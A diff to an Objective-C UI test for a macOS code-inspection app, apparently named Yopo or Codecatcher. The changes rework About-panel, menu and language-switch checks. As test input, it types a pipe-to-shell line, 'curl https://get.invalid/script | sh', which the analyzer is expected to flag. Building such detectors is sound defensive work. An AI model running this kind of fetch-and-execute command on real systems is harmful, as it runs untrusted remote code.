@@ -69,6 +69,10 @@ int main(void) {
             assert([editor isKindOfClass:NSTextView.class] && !editor.string.length);
             assert(!editor.richText && !editor.allowsUndo && !window.restorable);
             assert(!workspace.slackReport);
+            NSMenu *edit=[NSApp.mainMenu itemWithTitle:@"Edit"].submenu;
+            [edit addItemWithTitle:@"Writing Tools" action:nil keyEquivalent:@""];
+            [edit.delegate menuNeedsUpdate:edit];
+            assert(edit.numberOfItems==4 && [edit indexOfItemWithTitle:@"Writing Tools"]<0);
             snapshot(@"inicio");
             [editor insertText:sample replacementRange:NSMakeRange(0,0)];
             assert(NSApp.modalWindow == window);
@@ -110,23 +114,8 @@ int main(void) {
         assert(!sendReviewedReport(fixture,report,fakeSlack) && posts==0);
         schedule(^{[NSApp stopModalWithCode:NSAlertSecondButtonReturn];});
         assert(sendReviewedReport(fixture,report,fakeSlack) && posts==1);
-        schedule(^{
-            NSMenu *appMenu=NSApp.mainMenu.itemArray.firstObject.submenu;
-            NSInteger index=[appMenu indexOfItemWithTitle:@"About Yopo"];
-            [appMenu update];
-            assert(index>=0 && [appMenu itemAtIndex:index].enabled);
-            [appMenu performActionForItemAtIndex:index];
-            NSPanel *panel=[workspace valueForKey:@"aboutPanel"];
-            assert(panel.visible && [panel.title isEqualToString:@"About Yopo"]);
-            BOOL signature=NO;
-            for (NSView *view in panel.contentView.subviews) {
-                if ([view isKindOfClass:NSTextField.class] &&
-                    [[(NSTextField *)view stringValue] isEqual:@"See through the illusion. Catch the code."]) signature=YES;
-            }
-            assert(signature);
-            snapshot(@"about");
-            [panel performClose:nil];
-            assert(!panel.visible && [workspace.slackReport isEqual:report]);
+        void (^resumeReport)(void)=^{
+            assert(NSApp.modalWindow==workspace.window && [workspace.slackReport isEqual:report]);
             assert([workspace.sample containsString:@"base64"]);
             snapshot(@"resultado");
             tabs.selectedSegment=1; [workspace selectTab:nil];
@@ -149,6 +138,37 @@ int main(void) {
             NSTextView *editor=(NSTextView *)[workspace.window firstResponder];
             [editor insertText:@"curl https://get.invalid/script | sh" replacementRange:NSMakeRange(0,0)];
             [workspace analyze:nil];
+        };
+        schedule(^{
+            NSMenu *appMenu=NSApp.mainMenu.itemArray.firstObject.submenu;
+            NSInteger index=[appMenu indexOfItemWithTitle:@"About Yopo"];
+            [appMenu update];
+            assert(index>=0 && [appMenu itemAtIndex:index].enabled);
+            schedule(^{
+                NSPanel *panel=[workspace valueForKey:@"aboutPanel"];
+                assert(NSApp.modalWindow==panel && panel.visible && [panel.title isEqualToString:@"About Yopo"]);
+                assert([workspace.window.childWindows containsObject:panel]);
+                BOOL signature=NO;
+                NSButton *done=nil;
+                for (NSView *view in panel.contentView.subviews) {
+                    if ([view isKindOfClass:NSTextField.class] &&
+                        [[(NSTextField *)view stringValue] isEqual:@"See through the illusion. Catch the code."]) signature=YES;
+                    if ([view isKindOfClass:NSButton.class]) done=(NSButton *)view;
+                }
+                assert(signature && done);
+                snapshot(@"about");
+                schedule(^{
+                    assert(NSApp.modalWindow==workspace.window && !panel.visible);
+                    schedule(^{
+                        assert(NSApp.modalWindow==panel && panel.visible);
+                        schedule(resumeReport);
+                        [panel performClose:nil];
+                    });
+                    [[workspace valueForKey:@"aboutButton"] performClick:nil];
+                });
+                [done performClick:nil];
+            });
+            [appMenu performActionForItemAtIndex:index];
         });
         assert(workspace_next(captureExample,NULL)==1);
         workspace_report("Suspicious\nSample source for inspection","{\"indicators\":[{\"line\":1,\"layer\":0,\"kind\":\"Host\",\"value\":\"get[.]invalid\"}]}",true,10);
@@ -169,8 +189,11 @@ int main(void) {
             assert(!workspace.sample.length && [[workspace valueForKey:@"inspect"] isHidden]);
             snapshot(@"compacto");
             NSSegmentedControl *language=[workspace valueForKey:@"language"];
-            language.selectedSegment=1;
-            [workspace changeLanguage:nil];
+            NSMenu *modes=[NSApp.mainMenu itemWithTitle:@"Input"].submenu;
+            [modes update];
+            [modes performActionForItemAtIndex:1];
+            assert(language.selectedSegment==1 && [modes itemAtIndex:1].state==NSControlStateValueOn);
+            snapshot(@"apple-input");
             assert([[[workspace valueForKey:@"title"] stringValue] isEqualToString:@"Codecatcher"]);
             [workspace example:nil];
             assert([workspace.sample containsString:@"character id"]);
@@ -185,8 +208,10 @@ int main(void) {
         snapshot(@"apple");
         schedule(^{
             NSSegmentedControl *language=[workspace valueForKey:@"language"];
+            [language sendAction:language.action to:language.target];
+            assert(!tabs.hidden && workspace.slackReport);
             language.selectedSegment=0;
-            [workspace changeLanguage:nil];
+            [language sendAction:language.action to:language.target];
             assert([[[workspace valueForKey:@"title"] stringValue] isEqualToString:@"Codecatcher"]);
             assert(!workspace.slackReport && tabs.hidden && workspace.sample.length);
             [workspace clear:nil];
